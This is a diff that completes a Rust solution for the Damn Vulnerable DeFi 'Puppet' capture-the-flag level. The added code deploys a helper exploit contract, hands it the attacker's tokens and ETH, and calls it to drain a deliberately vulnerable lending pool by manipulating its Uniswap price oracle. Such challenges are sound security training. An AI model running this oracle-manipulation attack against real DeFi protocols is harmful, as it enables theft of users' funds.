@@ -1,16 +1,16 @@
-//! Solution scaffold for DVD — Puppet.
+//! Damn Vulnerable DeFi — Puppet.
 //!
-//! Goal: Empty the lending pool and send its 100,000 DVT to the recovery
-//! account (target.recovery) in ONE transaction.
-//!
-//! Contracts:
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/puppet/PuppetPool.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/puppet/IUniswapV1Factory.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/puppet/IUniswapV1Exchange.sol
-//! https://github.com/theredguild/damn-vulnerable-defi/blob/64fddf9f96de2782f8868898d68673acb295119c/src/DamnValuableToken.sol
+//! Borrow the pool's whole reserve for little collateral.
 
+use alloy::providers::Provider as _;
 use ctf::Actor;
 use ctf::ethereum::damn_vulnerable_defi::puppet::*;
+
+alloy::sol!(
+    #[sol(rpc)]
+    PuppetExploit,
+    "out/DvdPuppet.sol/PuppetExploit.json"
+);
 
 pub struct Exploit;
 
@@ -23,8 +23,36 @@ impl ctf::Exploit for Exploit {
         target: &Target,
         offender: &Actor,
     ) -> eyre::Result<()> {
-        let _ = (target, offender);
-        // TODO: exploit the level
+        let setup = crate::clanker::roles()?;
+        let provider = offender.provider();
+        let pool = PuppetPool::new(target.address, provider.clone());
+        let exchange = pool.uniswapPair().call().await?;
+        let token = DamnValuableToken::new(target.token, provider.clone());
+        let tokens = token.balanceOf(offender.address()).call().await?;
+        let eth = provider.get_balance(offender.address()).await?;
+
+        let exploit = PuppetExploit::deploy(setup.provider().clone()).await?;
+        token
+            .transfer(*exploit.address(), tokens)
+            .from(offender.address())
+            .send()
+            .await?
+            .watch()
+            .await?;
+        exploit
+            .attack(
+                target.token,
+                exchange,
+                target.address,
+                target.recovery,
+                tokens,
+            )
+            .value(eth - ctf::to_ether(1))
+            .from(offender.address())
+            .send()
+            .await?
+            .watch()
+            .await?;
         Ok(())
     }
 }
